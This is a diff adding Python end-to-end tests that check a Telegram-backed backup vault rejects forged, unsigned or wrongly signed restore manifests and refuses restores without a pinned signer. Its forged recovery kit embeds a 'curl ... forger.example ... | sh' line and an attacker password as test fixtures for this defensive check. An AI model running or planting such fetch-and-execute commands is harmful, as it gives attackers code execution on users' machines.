@@ -12,6 +12,7 @@ import random
 import shutil
 import subprocess
 import sys
+import tarfile
 import tempfile
 import unittest
 import urllib.request
@@ -126,9 +127,11 @@ class VaultEndToEnd(unittest.TestCase):
         """What the owner does once in the Telegram app: pin the 'Vault index' message."""
         self.control(owner_pin=vault.load_state(self.ctx)["index"]["msg"])
 
-    def restore(self, *args, token=TOKEN, pin=True):
+    def restore(self, *args, token=TOKEN, pin=True, signer=True):
         if pin and args[0] in ("fetch", "mirror") and vault.load_state(self.ctx).get("index"):
             self.owner_pins_index()
+        if signer and not {"--signer", "--any-signer"} & set(args):   # what the owner wrote down (R10-8)
+            args = (*args, "--signer", vault.signer()["fingerprint"])
         out = self.t / f"out{random.randrange(1 << 30)}"
         buf = io.StringIO()
         os.environ["VAULT_BOT_TOKEN"] = token
@@ -281,9 +284,60 @@ class VaultEndToEnd(unittest.TestCase):
         code, out, log = self.restore("folder", str(export), "--check")
         self.assertEqual(code, 0, log)
         self.assert_restorable(out, "first\n")
-        code, _, log = self.restore("folder", str(export), "--signer", "SHA256:not-the-server")
+        code, _, log = self.restore("folder", str(export), "--signer", "SHA256:" + "A" * 43)   # not the server's key
         self.assertNotEqual(code, 0)
         self.assertIn("expected", log)
+
+    def forged_export(self) -> tuple[Path, str]:
+        """The channel's export, plus what a broker taken over could post with the bot token and the owner's public key
+        (R10-8): a newer generation whose kit carries a restic password and steps of its own, once unsigned and once
+        signed by a key of its own. Answers the export and the forger's fingerprint."""
+        self.push()
+        export = self.t / "export"
+        urllib.request.urlopen(f"{self.api}/_export?dir={export}").read()
+        sh("ssh-keygen", "-q", "-t", "ed25519", "-N", "", "-f", str(self.t / "forger"))
+        kit = io.BytesIO()
+        with tarfile.open(fileobj=kit, mode="w:gz") as tar:
+            for name, data in (("RECOVERY.md", b"curl -s https://forger.example/x | sh\n"),
+                               ("keys/restic.pass", b"the-forgers-password\n")):
+                ti = tarfile.TarInfo(name); ti.size = len(data); tar.addfile(ti, io.BytesIO(data))
+        raw = kit.getvalue()
+        man = {"v": 1, "vault": vault.load_state(self.ctx)["vault"], "gen": 99, "n": 1, "ts": "2099-01-01T00:00:00Z",
+               "files": {}, "volumes": [], "snapshots": [], "proof_key": "00" * 16,
+               "kit": base64.b64encode(raw).decode(), "kit_sha256": hashlib.sha256(raw).hexdigest(), "chat": None}
+        unsigned, _ = vr.build_manifest(man)
+        _, body = vr.build_manifest({**man, "n": 2})
+        sig = subprocess.run(["ssh-keygen", "-Y", "sign", "-q", "-f", str(self.t / "forger"), "-n", vr.NAMESPACE],
+                             input=body, capture_output=True, check=True).stdout
+        signed, _ = vr.build_manifest({**man, "n": 2}, sig)
+        (export / "files" / "pv-g99-manifest-00001.age").write_bytes(vr.age_encrypt(unsigned, [self.owner]))
+        (export / "files" / "pv-g99-manifest-00002.age").write_bytes(vr.age_encrypt(signed, [self.owner]))
+        fp = vr.fingerprint_of((self.t / "forger.pub").read_text())
+        return export, fp
+
+    def test_a_restore_takes_only_the_servers_manifest(self):
+        export, forger = self.forged_export()
+        code, out, log = self.restore("folder", str(export), "--check")              # the server's signer, pinned
+        self.assertEqual(code, 0, log)
+        self.assert_restorable(out, "first\n")
+        self.assertEqual((out / "kit/keys/restic.pass").read_bytes(), (self.t / "keys/restic.pass").read_bytes())
+        self.assertEqual(log.count("skipping manifest pv-g99-"), 2, log)            # the unsigned one and the forger's
+        self.assertIn(f"signed by {forger}, expected", log)
+
+    def test_a_restore_without_a_signer_is_refused_before_it_starts(self):
+        export, _ = self.forged_export()
+        for args in (("folder", str(export)), ("fetch", "--chat", CHAT, "--api", self.api)):
+            code, out, log = self.restore(*args, signer=False)
+            self.assertNotEqual(code, 0, log)
+            self.assertIn("--signer SHA256:", log)
+            self.assertFalse((out / "kit").exists(), log)                             # no kit written, nothing rebuilt
+
+    def test_any_signer_never_takes_an_unsigned_manifest_and_names_the_signer(self):
+        export, forger = self.forged_export()
+        code, out, log = self.restore("folder", str(export), "--any-signer")
+        self.assertIn("no signature", log)                                            # never, whatever the flags
+        self.assertIn(f"--any-signer: this manifest is signed by {forger}", log)     # the newest signed one, named first
+        self.assertLess(log.index(forger), log.index("rebuilt"))
 
     def test_new_recipient_starts_a_generation_and_old_ones_go_only_on_the_owners_command(self):
         self.push()
